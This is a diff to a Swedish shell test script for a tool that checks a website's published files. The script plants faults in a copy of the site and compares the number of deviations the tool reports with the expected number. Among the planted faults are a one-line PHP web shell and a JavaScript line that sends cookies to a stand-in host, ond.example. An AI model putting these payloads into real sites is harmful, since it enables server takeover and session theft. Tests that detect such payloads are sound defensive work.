@@ -6,17 +6,29 @@ set -e
 ROT="$(cd "$(dirname "$0")/../.." && pwd)"; T="$1"
 rm -rf "$T"; mkdir -p "$T/kopia" "$T/forrad"
 VERKTYG="$ROT/verktyg/kontrollera_publicering.py"
+. "$ROT/docs/poc/referenser.env"
+
+# Kör verktyget och jämför antalet avvikelser med det väntade. Skriptet
+# slutar med felkod om något avsnitt ger ett annat antal.
+FEL=0
+kor() {
+  vantat="$1"; shift
+  ut=$("$@" 2>/dev/null) || true
+  printf '%s\n' "$ut"
+  fick=$(printf '%s\n' "$ut" | sed -n 's/.* \([0-9][0-9]*\) avvikelser\.$/\1/p' | tail -1)
+  if [ "$fick" != "$vantat" ]; then echo "FEL  väntat $vantat avvikelser, fick ${fick:-inget}"; FEL=$((FEL + 1)); fi
+}
 
 echo '== --katalog: oförändrad kopia av publika filer'
 # Listan över publika filer kommer från verktyget, så att den bara finns på ett ställe.
 python3 "$VERKTYG" --lista | (cd "$ROT" && tr '\n' '\0' | xargs -0 cp --parents -t "$T/kopia")
-python3 "$VERKTYG" --katalog "$T/kopia" 2>/dev/null || true
+kor 0 python3 "$VERKTYG" --katalog "$T/kopia"
 
 echo '== --katalog: inplanterad fil, ändrat skript, borttagen fil'
 printf '<?php system($_GET[0]);' > "$T/kopia/bilder/x.php"
 printf '\nfetch("https://ond.example/?"+document.cookie)\n' >> "$T/kopia/js/main.js"
 rm "$T/kopia/robots.txt"
-python3 "$VERKTYG" --katalog "$T/kopia" 2>/dev/null || true
+kor 3 python3 "$VERKTYG" --katalog "$T/kopia"
 
 echo '== --lokalt: ren kopia av arbetskopian'
 git clone -q "$ROT" "$T/forrad"
@@ -25,7 +37,7 @@ git clone -q "$ROT" "$T/forrad"
 (cd "$ROT" && git ls-files -z | xargs -0 cp --parents -t "$T/forrad")
 cd "$T/forrad"
 git add -A && git -c user.name=prov -c user.email=prov@example.invalid commit -qm arbetskopian --allow-empty
-python3 verktyg/kontrollera_publicering.py --lokalt 2>/dev/null || true
+kor 0 python3 verktyg/kontrollera_publicering.py --lokalt
 
 echo '== --lokalt: nio planterade fel'
 python3 - <<'E'
@@ -44,7 +56,7 @@ ed('sitemap.xml', lambda s: s.replace('artiklar.html</loc>', 'finns-inte.html</l
 ed('.well-known/security.txt', lambda s: re.sub(r'Expires: \S+', 'Expires: 2026-11-20T00:00:00.000Z', s))
 E
 git add -A
-python3 verktyg/kontrollera_publicering.py --lokalt 2>/dev/null || true
+kor 11 python3 verktyg/kontrollera_publicering.py --lokalt
 
 echo '== --lokalt: planterade dubbletter och motsägelser'
 git reset -q --hard
@@ -78,9 +90,12 @@ ed('index.html', lambda s: s.replace('<main id="innehall"', '<span id="PRIORITER
 ed('integritetspolicy.html', lambda s: s.replace('<h1', '\U000E0041<h1', 1))
 E2
 git add -A
-python3 verktyg/kontrollera_publicering.py --lokalt 2>/dev/null || true
+kor 16 python3 verktyg/kontrollera_publicering.py --lokalt
 
 
-echo '== --lokalt med verktyget från 5b90882 (före kodstädningen): samma planterade fel'
-git show 5b90882:verktyg/kontrollera_publicering.py > verktyg/kontrollera_publicering.py
-python3 verktyg/kontrollera_publicering.py --lokalt 2>/dev/null || true
+echo "== --lokalt med verktyget från $FORE_STADNING (före kodstädningen): samma planterade fel"
+git show "$FORE_STADNING":verktyg/kontrollera_publicering.py > verktyg/kontrollera_publicering.py
+kor 0 python3 verktyg/kontrollera_publicering.py --lokalt
+
+echo "verktyg.sh: $FEL avsnitt med annat antal avvikelser än väntat"
+[ "$FEL" -eq 0 ]
